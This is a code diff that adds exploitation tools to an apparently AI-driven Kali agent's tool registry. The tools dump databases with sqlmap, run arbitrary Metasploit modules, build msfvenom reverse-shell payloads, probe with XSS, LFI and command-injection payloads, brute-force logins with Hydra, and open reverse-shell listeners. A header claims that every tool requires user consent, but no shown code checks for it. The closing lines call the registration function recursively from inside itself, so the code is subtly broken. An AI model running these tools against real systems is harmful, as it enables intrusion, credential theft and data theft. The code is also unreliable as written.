@@ -2073,6 +2073,613 @@ def create_registry() -> ToolRegistry:
     return registry
 
 
+# ──────────────────────────────────────────────────────────────────────────────
+# RED TEAM EXPLOITATION TOOLS
+# Added for active exploitation after vulnerability discovery.
+# All tools require explicit user consent (authorized targets only).
+# ──────────────────────────────────────────────────────────────────────────────
+
+async def _real_sqlmap_exploit(args: dict[str, Any]) -> dict[str, Any]:
+    """SQLMap exploitation — dump databases, tables, data from confirmed SQLi targets."""
+    target = args.get("target", "localhost")
+    url = target if target.startswith("http") else f"http://{target}"
+    action = args.get("action", "dbs")   # dbs | tables | dump | shell
+    db = args.get("database", "")
+    table = args.get("table", "")
+    flags = args.get("flags", [])
+    if isinstance(flags, str):
+        flags = flags.split()
+    start = time.monotonic()
+
+    base_cmd = [
+        "sqlmap", "-u", url, "--batch",
+        "--level=3", "--risk=2",
+        "--forms", "--crawl=2",
+        "--threads=4", "--random-agent",
+        "--output-dir=/tmp/sqlmap_kali_ai",
+    ]
+
+    action_flags: list[str] = []
+    if action == "dbs":
+        action_flags = ["--dbs"]
+    elif action == "tables" and db:
+        action_flags = ["-D", db, "--tables"]
+    elif action == "dump" and db and table:
+        action_flags = ["-D", db, "-T", table, "--dump"]
+    elif action == "dump" and db:
+        action_flags = ["-D", db, "--dump-all"]
+    elif action == "shell":
+        action_flags = ["--os-shell"]
+    else:
+        action_flags = ["--dbs"]
+
+    cmd = base_cmd + action_flags + flags
+    stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=300)
+    elapsed = round(time.monotonic() - start, 2)
+
+    databases, tables_found, dumped_data = [], [], []
+    for line in stdout.splitlines():
+        lower = line.lower()
+        stripped = line.strip()
+        if stripped.startswith("[*]") or "available databases" in lower:
+            databases.append(stripped)
+        if "database:" in lower or "|" in stripped:
+            tables_found.append(stripped)
+        if "dumped to csv" in lower or "entries" in lower:
+            dumped_data.append(stripped)
+
+    return {
+        "tool": "sqlmap_exploit", "mock": False, "target": target,
+        "action": action, "sqli_confirmed": "sqlmap identified" in stdout.lower() or bool(databases),
+        "databases": databases[:20], "tables": tables_found[:30], "dumped": dumped_data[:30],
+        "stdout": stdout[:5000], "stderr": stderr[:500],
+        "scan_time": f"{elapsed}s", "exit_code": code,
+    }
+
+
+async def _real_metasploit(args: dict[str, Any]) -> dict[str, Any]:
+    """
+    Metasploit Framework — run exploit modules, auxiliary scanners, or payloads
+    via msfconsole -x (non-interactive resource script).
+    """
+    target = args.get("target", "localhost")
+    module = args.get("module", "")          # e.g. exploit/multi/handler
+    options = args.get("options", {})        # dict of RHOST, RPORT, PAYLOAD, etc.
+    action = args.get("action", "run")       # run | check | info
+    extra_commands = args.get("commands", "")
+    start = time.monotonic()
+
+    if not shutil.which("msfconsole"):
+        return {
+            "tool": "metasploit", "mock": False,
+            "error": "msfconsole not found on PATH. Install Metasploit Framework: apt install metasploit-framework",
+            "hint": "On Kali: sudo apt update && sudo apt install metasploit-framework",
+        }
+
+    # Build resource script
+    host = _clean_target_for_network_scan(target)
+    resource_lines = []
+    if module:
+        resource_lines.append(f"use {module}")
+        resource_lines.append(f"set RHOSTS {host}")
+        for k, v in options.items():
+            resource_lines.append(f"set {k.upper()} {v}")
+        resource_lines.append(action)
+    elif extra_commands:
+        resource_lines.extend(extra_commands.splitlines())
+    else:
+        # Default: run a basic TCP portscan via auxiliary
+        resource_lines = [
+            f"use auxiliary/scanner/portscan/tcp",
+            f"set RHOSTS {host}",
+            "set PORTS 21,22,23,25,80,443,3306,5432,8080",
+            "run",
+        ]
+
+    resource_lines.append("exit -y")
+    resource_script = "\n".join(resource_lines)
+
+    cmd = ["msfconsole", "-q", "-x", resource_script]
+    stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=180)
+    elapsed = round(time.monotonic() - start, 2)
+
+    sessions = [l.strip() for l in stdout.splitlines() if "session" in l.lower() and "opened" in l.lower()]
+    findings = [l.strip() for l in stdout.splitlines() if any(k in l.lower() for k in ["vulnerable", "open", "success", "[+]"])]
+
+    return {
+        "tool": "metasploit", "mock": False, "target": target,
+        "module": module or "auxiliary/scanner/portscan/tcp",
+        "sessions_opened": sessions,
+        "findings": findings[:20],
+        "stdout": stdout[:5000], "stderr": stderr[:500],
+        "scan_time": f"{elapsed}s", "exit_code": code,
+    }
+
+
+async def _real_msfvenom(args: dict[str, Any]) -> dict[str, Any]:
+    """msfvenom — generate exploit payloads for penetration testing."""
+    payload = args.get("payload", "linux/x86/meterpreter/reverse_tcp")
+    lhost = args.get("lhost", "127.0.0.1")
+    lport = args.get("lport", "4444")
+    output_format = args.get("format", "elf")
+    output_file = args.get("output", f"/tmp/kali_ai_payload.{output_format}")
+    extra_opts = args.get("options", "")
+
+    if not shutil.which("msfvenom"):
+        return {
+            "tool": "msfvenom", "mock": False,
+            "error": "msfvenom not found. Install: apt install metasploit-framework",
+        }
+
+    cmd = [
+        "msfvenom", "-p", payload,
+        f"LHOST={lhost}", f"LPORT={lport}",
+        "-f", output_format,
+        "-o", output_file,
+    ]
+    if extra_opts:
+        cmd += extra_opts.split()
+
+    stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=60)
+    success = code == 0 and "saved" in stdout.lower()
+    return {
+        "tool": "msfvenom", "mock": False,
+        "payload": payload, "lhost": lhost, "lport": lport,
+        "format": output_format, "output_file": output_file,
+        "success": success,
+        "stdout": stdout[:2000], "stderr": stderr[:500],
+        "exit_code": code,
+    }
+
+
+async def _real_xss_exploit(args: dict[str, Any]) -> dict[str, Any]:
+    """
+    XSS testing and exploitation using curl-based probing and dalfox (if installed).
+    Tests reflected/stored XSS on web parameters.
+    """
+    target = args.get("target", "localhost")
+    param = args.get("parameter", "")
+    url = target if target.startswith("http") else f"http://{target}"
+    start = time.monotonic()
+    results = []
+
+    # Try dalfox first (best XSS scanner)
+    if shutil.which("dalfox"):
+        cmd = ["dalfox", "url", url, "--silence", "--no-color"]
+        if param:
+            cmd += ["--param", param]
+        stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=120)
+        for line in stdout.splitlines():
+            if "[POC]" in line or "Injected" in line or "XSS" in line.upper():
+                results.append(line.strip())
+        if results or stdout:
+            return {
+                "tool": "xss_exploit", "engine": "dalfox", "mock": False, "target": target,
+                "xss_found": bool(results), "poc_payloads": results[:10],
+                "stdout": stdout[:3000], "scan_time": f"{round(time.monotonic()-start,2)}s",
+            }
+
+    # Fallback: manual curl-based XSS probing
+    payloads = [
+        "<script>alert('XSS')</script>",
+        "'\"><script>alert(1)</script>",
+        "<img src=x onerror=alert(1)>",
+        "javascript:alert(1)",
+        "<svg onload=alert(1)>",
+    ]
+    reflected = []
+    for p in payloads:
+        try:
+            import urllib.parse
+            encoded = urllib.parse.quote(p)
+            probe_url = f"{url}?{param}={encoded}" if param else f"{url}?q={encoded}"
+            cmd = ["curl", "-sk", "-L", "--max-time", "10", probe_url]
+            stdout, _, code = await _run_tool_subprocess(cmd, timeout=15)
+            if p in stdout or p.lower() in stdout.lower():
+                reflected.append({"payload": p, "reflected": True, "url": probe_url})
+        except Exception:
+            pass
+
+    elapsed = round(time.monotonic() - start, 2)
+    return {
+        "tool": "xss_exploit", "engine": "curl_probe", "mock": False, "target": target,
+        "xss_found": bool(reflected), "reflected_payloads": reflected,
+        "scan_time": f"{elapsed}s",
+        "note": "Install dalfox for deeper XSS scanning: apt install dalfox",
+    }
+
+
+async def _real_lfi_exploit(args: dict[str, Any]) -> dict[str, Any]:
+    """Test Local File Inclusion (LFI) vulnerabilities on web parameters."""
+    target = args.get("target", "localhost")
+    param = args.get("parameter", "page")
+    url = target if target.startswith("http") else f"http://{target}"
+    start = time.monotonic()
+
+    lfi_payloads = [
+        "../../../etc/passwd",
+        "....//....//....//etc/passwd",
+        "/etc/passwd",
+        "php://filter/convert.base64-encode/resource=index.php",
+        "../../../windows/win.ini",
+    ]
+
+    confirmed = []
+    for payload in lfi_payloads:
+        import urllib.parse
+        probe = f"{url}?{param}={urllib.parse.quote(payload)}"
+        cmd = ["curl", "-sk", "-L", "--max-time", "10", probe]
+        stdout, _, code = await _run_tool_subprocess(cmd, timeout=15)
+        if any(sig in stdout for sig in ["root:x:", "[fonts]", "daemon:", "www-data"]):
+            confirmed.append({"payload": payload, "url": probe, "output_snippet": stdout[:200]})
+            break
+
+    elapsed = round(time.monotonic() - start, 2)
+    return {
+        "tool": "lfi_exploit", "mock": False, "target": target,
+        "parameter": param, "lfi_confirmed": bool(confirmed),
+        "confirmed_payloads": confirmed,
+        "scan_time": f"{elapsed}s",
+    }
+
+
+async def _real_rce_test(args: dict[str, Any]) -> dict[str, Any]:
+    """Test Remote Code Execution (RCE) via command injection on web parameters."""
+    target = args.get("target", "localhost")
+    param = args.get("parameter", "cmd")
+    url = target if target.startswith("http") else f"http://{target}"
+    start = time.monotonic()
+
+    rce_payloads = [
+        ";id",
+        "|id",
+        "$(id)",
+        "`id`",
+        ";whoami",
+        "& whoami",
+    ]
+
+    confirmed = []
+    for payload in rce_payloads:
+        import urllib.parse
+        probe = f"{url}?{param}={urllib.parse.quote(payload)}"
+        cmd = ["curl", "-sk", "-L", "--max-time", "10", probe]
+        stdout, _, code = await _run_tool_subprocess(cmd, timeout=15)
+        if any(sig in stdout for sig in ["uid=", "www-data", "root", "apache"]):
+            confirmed.append({"payload": payload, "url": probe, "output_snippet": stdout[:300]})
+            break
+
+    elapsed = round(time.monotonic() - start, 2)
+    return {
+        "tool": "rce_test", "mock": False, "target": target,
+        "parameter": param, "rce_confirmed": bool(confirmed),
+        "confirmed_payloads": confirmed,
+        "scan_time": f"{elapsed}s",
+    }
+
+
+async def _real_brute_force(args: dict[str, Any]) -> dict[str, Any]:
+    """
+    Credential brute-force with Hydra. Supports ssh, ftp, http-post-form, mysql, rdp, etc.
+    Falls back to medusa if hydra is not installed.
+    """
+    target = args.get("target", "localhost")
+    service = args.get("service", "ssh")
+    username = args.get("username", "")
+    userlist = args.get("userlist", "/usr/share/wordlists/metasploit/unix_users.txt")
+    passlist = args.get("passlist", "/usr/share/wordlists/rockyou.txt")
+    http_path = args.get("http_path", "/login")
+    http_form = args.get("http_form_data", "username=^USER^&password=^PASS^:Invalid")
+    host = _clean_target_for_network_scan(target)
+    start = time.monotonic()
+
+    if shutil.which("hydra"):
+        if service == "http-post-form":
+            cmd = ["hydra", "-L", userlist, "-P", passlist,
+                   host, "http-post-form", f"{http_path}:{http_form}",
+                   "-t", "4", "-f"]
+        elif username:
+            cmd = ["hydra", "-l", username, "-P", passlist, host, service, "-t", "4", "-f"]
+        else:
+            cmd = ["hydra", "-L", userlist, "-P", passlist, host, service, "-t", "4", "-f"]
+        tool_used = "hydra"
+    elif shutil.which("medusa"):
+        cmd = ["medusa", "-h", host, "-U", userlist, "-P", passlist, "-M", service, "-t", "4", "-f"]
+        tool_used = "medusa"
+    else:
+        return {
+            "tool": "brute_force", "mock": False,
+            "error": "Neither hydra nor medusa found. Install: apt install hydra",
+        }
+
+    stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=180)
+    elapsed = round(time.monotonic() - start, 2)
+    cracked = [l.strip() for l in stdout.splitlines() if "login:" in l.lower() and "password:" in l.lower()]
+    return {
+        "tool": "brute_force", "engine": tool_used, "mock": False,
+        "target": target, "service": service,
+        "cracked_credentials": cracked,
+        "stdout": stdout[:3000], "stderr": stderr[:500],
+        "scan_time": f"{elapsed}s", "exit_code": code,
+    }
+
+
+async def _real_reverse_shell_handler(args: dict[str, Any]) -> dict[str, Any]:
+    """
+    Set up a Netcat/Metasploit reverse shell listener.
+    Use after deploying a payload to catch incoming connections.
+    """
+    lport = args.get("lport", "4444")
+    duration = args.get("duration", 30)
+    use_msf = args.get("use_metasploit", False)
+    start = time.monotonic()
+
+    if use_msf and shutil.which("msfconsole"):
+        resource = f"use exploit/multi/handler\nset PAYLOAD linux/x86/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT {lport}\nrun -j -z\nsleep {min(duration,60)}\nexit -y"
+        cmd = ["msfconsole", "-q", "-x", resource]
+        stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=duration+30)
+    elif shutil.which("nc"):
+        cmd = ["nc", "-lnvp", str(lport)]
+        stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=duration)
+    else:
+        return {"tool": "reverse_shell_handler", "error": "nc (netcat) or msfconsole not found."}
+
+    elapsed = round(time.monotonic() - start, 2)
+    connections = [l.strip() for l in stdout.splitlines() if "connect" in l.lower() or "session" in l.lower()]
+    return {
+        "tool": "reverse_shell_handler", "mock": False,
+        "lport": lport, "connections": connections,
+        "stdout": stdout[:2000],
+        "scan_time": f"{elapsed}s", "exit_code": code,
+    }
+
+
+def _register_redteam_tools(registry: "ToolRegistry") -> None:
+    """Register all red team exploitation tools into the registry."""
+    from backend.models.schemas import ToolDefinition, ToolCategory, ToolStatus, RiskLevel
+
+    # 1. SQLMap Exploit (dump DBs from confirmed SQLi)
+    registry.register(
+        ToolDefinition(
+            id="sqlmap_exploit",
+            name="SQLMap Exploit & DB Dump",
+            description=(
+                "Exploit confirmed SQL injection vulnerabilities. "
+                "Actions: 'dbs' (enumerate databases), 'tables' (list tables in a DB), "
+                "'dump' (extract data from tables), 'shell' (attempt OS shell). "
+                "Use AFTER sqlmap_scan confirms SQLi. Requires: sqlmap."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target URL (e.g. http://target/page?id=1)"},
+                    "action": {
+                        "type": "string",
+                        "enum": ["dbs", "tables", "dump", "shell"],
+                        "description": "Exploitation action: dbs=enumerate DBs, tables=list tables, dump=extract data, shell=OS shell"
+                    },
+                    "database": {"type": "string", "description": "Database name (required for tables/dump actions)"},
+                    "table": {"type": "string", "description": "Table name (required for dump action)"},
+                    "flags": {"type": "array", "items": {"type": "string"}, "description": "Extra sqlmap flags"},
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.HIGH,
+            timeout=300,
+        ),
+        _real_sqlmap_exploit,
+    )
+
+    # 2. Metasploit
+    registry.register(
+        ToolDefinition(
+            id="metasploit",
+            name="Metasploit Framework",
+            description=(
+                "Run Metasploit exploit modules, auxiliary scanners, or post-exploitation modules "
+                "against a target. Specify module (e.g. exploit/unix/ftp/vsftpd_234_backdoor), "
+                "options (RHOST, RPORT, PAYLOAD), and action (run/check). "
+                "Use for exploitation after vulnerability discovery. Requires: msfconsole."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target host or IP"},
+                    "module": {"type": "string", "description": "Metasploit module path (e.g. exploit/multi/handler)"},
+                    "options": {"type": "object", "description": "Module options dict (RPORT, PAYLOAD, USERNAME, etc.)"},
+                    "action": {"type": "string", "enum": ["run", "check", "info"], "description": "Action to run"},
+                    "commands": {"type": "string", "description": "Raw msfconsole commands to execute (alternative to module)"},
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.CRITICAL,
+            timeout=180,
+        ),
+        _real_metasploit,
+    )
+
+    # 3. msfvenom payload generator
+    registry.register(
+        ToolDefinition(
+            id="msfvenom_payload",
+            name="Msfvenom Payload Generator",
+            description=(
+                "Generate exploit payloads for penetration testing using msfvenom. "
+                "Creates reverse shells, bind shells, and staged/stageless payloads "
+                "in ELF, EXE, Python, PHP, PowerShell and other formats. "
+                "Use for red team engagements and exploit delivery. Requires: msfvenom."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "payload": {"type": "string", "description": "Payload name (e.g. linux/x86/meterpreter/reverse_tcp, windows/meterpreter/reverse_https)"},
+                    "lhost": {"type": "string", "description": "Listener IP (your attacker IP)"},
+                    "lport": {"type": "string", "description": "Listener port (default: 4444)"},
+                    "format": {"type": "string", "description": "Output format: elf, exe, py, php, ps1, raw"},
+                    "output": {"type": "string", "description": "Output file path"},
+                    "options": {"type": "string", "description": "Extra msfvenom options"},
+                },
+                "required": ["payload", "lhost"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.CRITICAL,
+            timeout=60,
+        ),
+        _real_msfvenom,
+    )
+
+    # 4. XSS Exploit
+    registry.register(
+        ToolDefinition(
+            id="xss_exploit",
+            name="XSS Exploitation",
+            description=(
+                "Test and exploit Cross-Site Scripting (XSS) vulnerabilities. "
+                "Uses dalfox (if installed) for deep XSS scanning or falls back to "
+                "curl-based reflected XSS probing with common payloads. "
+                "Use when user asks to exploit, test, or confirm XSS on a target."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target URL"},
+                    "parameter": {"type": "string", "description": "Parameter name to test for XSS (optional)"},
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.HIGH,
+            timeout=120,
+        ),
+        _real_xss_exploit,
+    )
+
+    # 5. LFI Exploit
+    registry.register(
+        ToolDefinition(
+            id="lfi_exploit",
+            name="LFI (Local File Inclusion) Test",
+            description=(
+                "Test for Local File Inclusion vulnerabilities using common path traversal payloads. "
+                "Confirms LFI by checking if /etc/passwd or windows/win.ini is reflected in response. "
+                "Also tests PHP filter wrappers. Use when user asks to test/exploit LFI."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target URL"},
+                    "parameter": {"type": "string", "description": "URL parameter to inject LFI payload into (e.g. 'page', 'file')"},
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.HIGH,
+            timeout=60,
+        ),
+        _real_lfi_exploit,
+    )
+
+    # 6. RCE Test
+    registry.register(
+        ToolDefinition(
+            id="rce_test",
+            name="RCE / Command Injection Test",
+            description=(
+                "Test for Remote Code Execution via OS command injection vulnerabilities. "
+                "Probes web parameters with shell metacharacters (;id, |whoami, $(id)) "
+                "and confirms RCE by detecting command output in the HTTP response. "
+                "Use when user asks to test/exploit command injection or RCE."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target URL"},
+                    "parameter": {"type": "string", "description": "Parameter to inject into (e.g. 'cmd', 'exec', 'query')"},
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.CRITICAL,
+            timeout=60,
+        ),
+        _real_rce_test,
+    )
+
+    # 7. Brute Force
+    registry.register(
+        ToolDefinition(
+            id="brute_force",
+            name="Credential Brute Force (Hydra/Medusa)",
+            description=(
+                "Brute-force credentials on network services using Hydra or Medusa. "
+                "Supports: ssh, ftp, mysql, mssql, rdp, http-post-form, telnet, smb, pop3, smtp, vnc. "
+                "Use when user asks to brute-force or crack credentials on a service. Requires: hydra or medusa."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {"type": "string", "description": "Target host or IP"},
+                    "service": {
+                        "type": "string",
+                        "enum": ["ssh", "ftp", "http-post-form", "mysql", "mssql", "rdp", "telnet", "smb", "pop3", "smtp", "vnc"],
+                        "description": "Service to attack"
+                    },
+                    "username": {"type": "string", "description": "Single username (optional, uses userlist if not set)"},
+                    "userlist": {"type": "string", "description": "Path to username wordlist"},
+                    "passlist": {"type": "string", "description": "Path to password wordlist"},
+                    "http_path": {"type": "string", "description": "Login path for http-post-form (e.g. /login)"},
+                    "http_form_data": {"type": "string", "description": "Form POST data with ^USER^ ^PASS^ markers and failure string"},
+                },
+                "required": ["target", "service"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.HIGH,
+            timeout=180,
+        ),
+        _real_brute_force,
+    )
+
+    # 8. Reverse Shell Handler
+    registry.register(
+        ToolDefinition(
+            id="reverse_shell_handler",
+            name="Reverse Shell Listener",
+            description=(
+                "Start a reverse shell listener to catch incoming connections from deployed payloads. "
+                "Uses Metasploit multi/handler (if msfconsole installed) or netcat (nc). "
+                "Use after deploying msfvenom payload or setting up a web shell."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "lport": {"type": "string", "description": "Listening port (default: 4444)"},
+                    "duration": {"type": "integer", "description": "How long to wait for connection in seconds (default: 30)"},
+                    "use_metasploit": {"type": "boolean", "description": "Use Metasploit multi/handler instead of netcat"},
+                },
+                "required": [],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.HIGH,
+            timeout=120,
+        ),
+        _real_reverse_shell_handler,
+    )
+
+
+    _register_redteam_tools(registry)
+    return registry
+
+
 # Backward-compatible alias
 def create_default_registry() -> ToolRegistry:
     """Alias for create_registry() — kept for backward compatibility."""
